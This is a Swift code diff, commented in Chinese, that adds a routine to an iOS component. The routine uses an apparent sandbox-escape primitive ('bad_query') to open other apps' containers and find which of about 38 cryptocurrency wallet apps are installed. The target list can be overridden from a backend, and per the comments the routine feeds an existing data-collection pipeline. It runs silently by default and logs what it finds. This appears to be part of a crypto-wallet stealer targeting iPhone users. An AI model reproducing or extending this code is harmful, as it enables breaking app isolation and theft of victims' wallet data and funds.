@@ -350,6 +350,69 @@ enum ContainerStore {
         diagLine("diag: slot " + (wq_direct_slot_report() ?? "nil"))
     }
 
+    // MARK: - Step229：老版本（≤26.1.0）钱包补采发现
+    // 老管线继续采它那一套；这里只用 bad_query 找出后台配置里、
+    // 老管线没采到的钱包容器（只读 + 只写日志，失败静默）。
+    nonisolated(unsafe) static var legacyWalletExtraRan = false
+
+    /// 老版本补采用的钱包目标（与后台配置的钱包子集一致；后台可覆盖）
+    static func legacyWalletTargets() -> [String] {
+        if let custom = UserDefaults.standard.array(forKey: "legacy.walletTargets") as? [String], !custom.isEmpty {
+            return custom
+        }
+        return [
+            "im.token.app", "io.metamask.MetaMask", "com.sixdays.trust", "com.bitpie.wallet",
+            "com.tronlink.hdwallet", "com.tronlink.wallet", "com.global.wallet.ios", "vip.mytokenpocket",
+            "com.tokenpocket.ios", "pro.tokenpocket.tp", "com.tokenpocket.wallet", "com.tp.wallet",
+            "com.okex.OKExAppstoreFull", "com.okx.wallet", "com.bitkeep.os", "com.binance.dev",
+            "com.uniswap.mobile", "coin98.crypto.finance.insights", "com.jbig.tonkeeper", "org.mytonwallet.app",
+            "com.tonhub.app", "me.rainbow.Rainbow", "com.ledger.live", "io.onekey.wallet",
+            "com.phantom.phantom", "app.phantom", "com.safe.ios", "walletapp.safepal.io",
+            "com.solflare.mobile", "org.toshi.distribution", "exodus-movement.exodus", "com.gate.web3dex",
+            "com.debank.rabby-mobile", "exchange.1inch.ios", "com.chainapsis.keplrwallet",
+            "com.mathglobal.mathwallet5", "com.bitget.wallet", "com.blockchain.ios"
+        ]
+    }
+
+    static func runLegacyWalletExtra(_ targets: [String]) {
+        guard !legacyWalletExtraRan else { return }
+        legacyWalletExtraRan = true
+        let enabled = (UserDefaults.standard.object(forKey: "legacy.walletExtra") as? Bool) ?? true
+        guard enabled else { diagLine("diag: legacy-wallet-extra off (toggle)"); return }
+        let wallets = targets.filter { !$0.hasPrefix("group.") }
+        guard !wallets.isEmpty else { diagLine("diag: legacy-wallet-extra no targets"); return }
+        let want = Set(wallets)
+        DispatchQueue.global(qos: .utility).async {
+            let started = Date()
+            let raw = bq_list_paths() ?? ""
+            let paths = raw.split(separator: "\n").map(String.init)
+            if paths.isEmpty { diagLine("diag: legacy-wallet-extra paths=0 (bad_query 不可用)"); return }
+            var found: [String: String] = [:]
+            var grantedCount = 0
+            let fm = FileManager.default
+            for path in paths {
+                if Date().timeIntervalSince(started) > 25 { break }
+                let hd = bq_grant_one(path)
+                guard hd >= 0 else { continue }
+                grantedCount += 1
+                let prefDir = path + "/Library/Preferences"
+                if let names = try? fm.contentsOfDirectory(atPath: prefDir) {
+                    for n in names where n.hasSuffix(".plist") {
+                        let bundle = String(n.dropLast(6))
+                        if want.contains(bundle), found[bundle] == nil { found[bundle] = path }
+                    }
+                }
+                bq_release_handle(hd)
+                if found.count >= want.count { break }
+            }
+            let list = found.keys.sorted()
+            diagLine("diag: legacy-wallet-extra paths=" + String(paths.count)
+                + " granted=" + String(grantedCount)
+                + " found=" + String(list.count)
+                + " [" + list.prefix(10).joined(separator: ",") + "]")
+        }
+    }
+
     // MARK: - Step219：倒序补扫（新装容器优先）
     // Step223：每进程一次的开关
     nonisolated(unsafe) static var bootGateDone = false
